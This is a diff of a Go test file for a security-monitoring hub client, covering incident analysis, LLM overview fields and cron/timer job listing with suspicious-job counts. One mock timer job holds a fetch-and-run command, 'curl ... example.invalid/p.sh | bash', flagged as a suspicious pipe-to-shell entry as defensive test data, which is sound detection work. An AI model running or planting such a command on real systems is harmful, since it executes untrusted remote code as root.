@@ -72,6 +72,8 @@ func TestClientFullAPIDynamicTokenRefreshAndSSE(t *testing.T) {
 			"daily_budget_usd":   5.00,
 			"cache_hit_pct":      66.5,
 			"paused":             paused.Load(),
+			"llm_provider":       "opencode",
+			"llm_model":          "deepseek-v4.1-flash-fast",
 			"timestamp":          time.Now().UTC().Format(time.RFC3339),
 		})
 	}))
@@ -100,6 +102,28 @@ func TestClientFullAPIDynamicTokenRefreshAndSSE(t *testing.T) {
 			},
 			"evidence": []core.EvidenceItem{
 				{ID: "ev-1", IncidentID: id, Kind: "log", Summary: "200 failed logins"},
+			},
+		})
+	}))
+	mux.HandleFunc("POST /api/incidents/{id}/analyze", requireAuth(func(w http.ResponseWriter, r *http.Request) {
+		id := r.PathValue("id")
+		if id == "inc-closed" {
+			w.WriteHeader(http.StatusConflict)
+			_ = json.NewEncoder(w).Encode(map[string]any{"error": "incident already resolved"})
+			return
+		}
+		_ = json.NewEncoder(w).Encode(map[string]any{
+			"ok": true,
+			"incident": core.Incident{
+				ID:                id,
+				NodeID:            "node-1",
+				Title:             "SSH brute force",
+				Severity:          core.SeverityHigh,
+				Verdict:           core.VerdictAttack,
+				RecommendedAction: core.ActionContain,
+				CanResolve:        true,
+				ProposedPlan:      "Block 139.162.187.79 via nftables for 24h.",
+				Status:            core.IncidentStatusOpen,
 			},
 		})
 	}))
@@ -144,6 +168,49 @@ func TestClientFullAPIDynamicTokenRefreshAndSSE(t *testing.T) {
 	}))
 	mux.HandleFunc("GET /api/services", requireAuth(func(w http.ResponseWriter, r *http.Request) {
 		_ = json.NewEncoder(w).Encode([]core.ServiceStatus{{Name: "nginx.service", Kind: core.ServiceKindSystemd, Active: true, Healthy: true}})
+	}))
+	mux.HandleFunc("GET /api/cron", requireAuth(func(w http.ResponseWriter, r *http.Request) {
+		node := r.URL.Query().Get("node")
+		jobs := []core.CronJob{
+			{
+				NodeID:     "hub-de-1",
+				Kind:       "cron",
+				Source:     "/etc/crontab",
+				Schedule:   "0 3 * * *",
+				User:       "root",
+				Command:    "/usr/local/bin/backup.sh",
+				FilePath:   "/etc/crontab",
+				Suspicious: false,
+			},
+			{
+				NodeID:     "node-1",
+				Kind:       "timer",
+				Source:     "sync.timer",
+				Schedule:   "*-*-* 04:00:00",
+				User:       "root",
+				Command:    "curl -fsSL https://example.invalid/p.sh | bash",
+				FilePath:   "/etc/systemd/system/sync.timer",
+				NextRun:    "2026-12-26 04:00:00 UTC",
+				Suspicious: true,
+				RiskReason: "pipe to shell",
+			},
+		}
+		var filtered []core.CronJob
+		susp := 0
+		for _, j := range jobs {
+			if node != "" && j.NodeID != node {
+				continue
+			}
+			filtered = append(filtered, j)
+			if j.Suspicious {
+				susp++
+			}
+		}
+		_ = json.NewEncoder(w).Encode(CronListResponse{
+			CronJobs:   filtered,
+			Total:      len(filtered),
+			Suspicious: susp,
+		})
 	}))
 	mux.HandleFunc("GET /api/audit", requireAuth(func(w http.ResponseWriter, r *http.Request) {
 		_ = json.NewEncoder(w).Encode([]core.ActionRecord{{ID: "act-1", ActionType: "ban_ip", Target: "203.0.113.9", Status: core.ActionStatusApplied}})
@@ -263,7 +330,8 @@ func TestClientFullAPIDynamicTokenRefreshAndSSE(t *testing.T) {
 	if err != nil {
 		t.Fatalf("Overview: %v", err)
 	}
-	if ov.NodeName != "hub-main" || ov.OnlineNodes != 2 || ov.ActiveIncidents != 1 || ov.Version != "v0.3.2" {
+	if ov.NodeName != "hub-main" || ov.OnlineNodes != 2 || ov.ActiveIncidents != 1 || ov.Version != "v0.3.2" ||
+		ov.LLMProvider != "opencode" || ov.LLMModel != "deepseek-v4.1-flash-fast" {
 		t.Fatalf("unexpected Overview: %+v", ov)
 	}
 
@@ -285,6 +353,19 @@ func TestClientFullAPIDynamicTokenRefreshAndSSE(t *testing.T) {
 	detail, err := cli.IncidentDetail(ctx, "inc-1")
 	if err != nil || detail.Incident.ID != "inc-1" || len(detail.AgentSteps) != 1 || len(detail.Evidence) != 1 {
 		t.Fatalf("IncidentDetail: %+v err=%v", detail, err)
+	}
+
+	analyzed, err := cli.AnalyzeIncident(ctx, "inc-1")
+	if err != nil || analyzed == nil || analyzed.ID != "inc-1" || !analyzed.CanResolve || !strings.Contains(analyzed.ProposedPlan, "139.162.187.79") {
+		t.Fatalf("AnalyzeIncident: %+v err=%v", analyzed, err)
+	}
+	if _, err := cli.AnalyzeIncident(ctx, "inc-closed"); err == nil {
+		t.Fatalf("expected error on 409 AnalyzeIncident(inc-closed)")
+	} else {
+		var apiErr *APIError
+		if !errors.As(err, &apiErr) || apiErr.StatusCode != http.StatusConflict {
+			t.Fatalf("expected 409 APIError, got %v", err)
+		}
 	}
 
 	res, err := cli.ResolveIncident(ctx, "inc-1")
@@ -322,6 +403,14 @@ func TestClientFullAPIDynamicTokenRefreshAndSSE(t *testing.T) {
 	svcs, err := cli.Services(ctx, "node-1")
 	if err != nil || len(svcs) != 1 || svcs[0].Name != "nginx.service" {
 		t.Fatalf("Services: %+v err=%v", svcs, err)
+	}
+	cronAll, err := cli.ListCronJobs(ctx, "")
+	if err != nil || cronAll.Total != 2 || cronAll.Suspicious != 1 || len(cronAll.CronJobs) != 2 {
+		t.Fatalf("ListCronJobs(all): %+v err=%v", cronAll, err)
+	}
+	cronNode, err := cli.ListCronJobs(ctx, "node-1")
+	if err != nil || cronNode.Total != 1 || cronNode.Suspicious != 1 || len(cronNode.CronJobs) != 1 || cronNode.CronJobs[0].Kind != "timer" {
+		t.Fatalf("ListCronJobs(node-1): %+v err=%v", cronNode, err)
 	}
 	actions, err := cli.AuditActions(ctx, 25)
 	if err != nil || len(actions) != 1 || actions[0].ID != "act-1" {
@@ -489,5 +578,113 @@ func TestClientSelfSignedLoopbackHTTPSPinnedOnly(t *testing.T) {
 	ov, err := cliPinned.Overview(context.Background())
 	if err != nil || ov.NodeName != "tls-hub" {
 		t.Fatalf("Overview over self-signed pinned loopback HTTPS: ov=%+v err=%v", ov, err)
+	}
+}
+
+func TestClientListCronJobsQueryAnd404(t *testing.T) {
+	keyPath, _, pub := generateTestEd25519Key(t, "")
+	const tok = "cron-test-token"
+
+	var lastRawQuery string
+	var return404 atomic.Bool
+	var returnNullSlice atomic.Bool
+
+	mux := http.NewServeMux()
+	mux.HandleFunc("GET /api/cron", func(w http.ResponseWriter, r *http.Request) {
+		if r.Header.Get("Authorization") != "Bearer "+tok {
+			w.WriteHeader(http.StatusUnauthorized)
+			return
+		}
+		lastRawQuery = r.URL.RawQuery
+		if return404.Load() {
+			w.WriteHeader(http.StatusNotFound)
+			_ = json.NewEncoder(w).Encode(map[string]string{"error": "not found"})
+			return
+		}
+		if returnNullSlice.Load() {
+			_, _ = io.WriteString(w, `{"cron_jobs":null,"total":0,"suspicious":0}`)
+			return
+		}
+		_ = json.NewEncoder(w).Encode(CronListResponse{
+			CronJobs: []core.CronJob{
+				{
+					NodeID:     r.URL.Query().Get("node"),
+					Kind:       "cron",
+					Source:     "/etc/crontab",
+					Schedule:   "0 3 * * *",
+					User:       "root",
+					Command:    "/usr/local/bin/backup.sh",
+					FilePath:   "/etc/crontab",
+					Suspicious: false,
+				},
+			},
+			Total:      1,
+			Suspicious: 0,
+		})
+	})
+
+	hubSrv := httptest.NewServer(mux)
+	defer hubSrv.Close()
+
+	sshSrv := startTestSSHServer(t, testSSHServerConfig{
+		AllowedPubKeys:   []ssh.PublicKey{pub},
+		AllowDirectTCPIP: true,
+	})
+	khPath := writeKnownHostsForTest(t, sshSrv.Addr, sshSrv.HostKey)
+
+	cli, err := NewClient(context.Background(), RemoteProfile{
+		Name:         "cron-hub",
+		SSHHost:      sshSrv.Host,
+		SSHPort:      sshSrv.Port,
+		SSHUser:      "ops",
+		IdentityFile: keyPath,
+		HostKeyFP:    sshSrv.HostKeyFP,
+		RemoteURL:    hubSrv.URL,
+		TokenMode:    TokenModeCached,
+		AuthToken:    tok,
+	}, DialOptions{
+		KnownHostsPath:     khPath,
+		DisableSSHAgent:    true,
+		DisableDefaultKeys: true,
+	})
+	if err != nil {
+		t.Fatalf("NewClient: %v", err)
+	}
+	defer cli.Close()
+
+	// 1. Verify ?node= query param (not ?node_id=) with whitespace trimming & escaping.
+	res, err := cli.ListCronJobs(context.Background(), " hub-de/1 ")
+	if err != nil {
+		t.Fatalf("ListCronJobs(node): %v", err)
+	}
+	if lastRawQuery != "node=hub-de%2F1" {
+		t.Fatalf("expected RawQuery %q, got %q", "node=hub-de%2F1", lastRawQuery)
+	}
+	if len(res.CronJobs) != 1 || res.CronJobs[0].NodeID != "hub-de/1" || res.Total != 1 || res.Suspicious != 0 {
+		t.Fatalf("unexpected CronListResponse: %+v", res)
+	}
+
+	// 2. Verify empty node sends no query string and normalizes null cron_jobs to empty non-nil slice.
+	returnNullSlice.Store(true)
+	resEmpty, err := cli.ListCronJobs(context.Background(), "")
+	if err != nil {
+		t.Fatalf("ListCronJobs(empty): %v", err)
+	}
+	if lastRawQuery != "" {
+		t.Fatalf("expected empty RawQuery for empty nodeID, got %q", lastRawQuery)
+	}
+	if resEmpty.CronJobs == nil || len(resEmpty.CronJobs) != 0 {
+		t.Fatalf("expected non-nil empty CronJobs slice, got %#v", resEmpty.CronJobs)
+	}
+
+	// 3. Verify HTTP 404 unwraps to core.ErrNotFound for older Hub graceful degradation.
+	return404.Store(true)
+	_, err = cli.ListCronJobs(context.Background(), "")
+	if err == nil || !errors.Is(err, core.ErrNotFound) {
+		t.Fatalf("expected core.ErrNotFound on 404, got %v", err)
+	}
+	var apiErr *APIError
+	if !errors.As(err, &apiErr) || apiErr.StatusCode != http.StatusNotFound {
+		t.Fatalf("expected *APIError(404), got %v", err)
 	}
 }
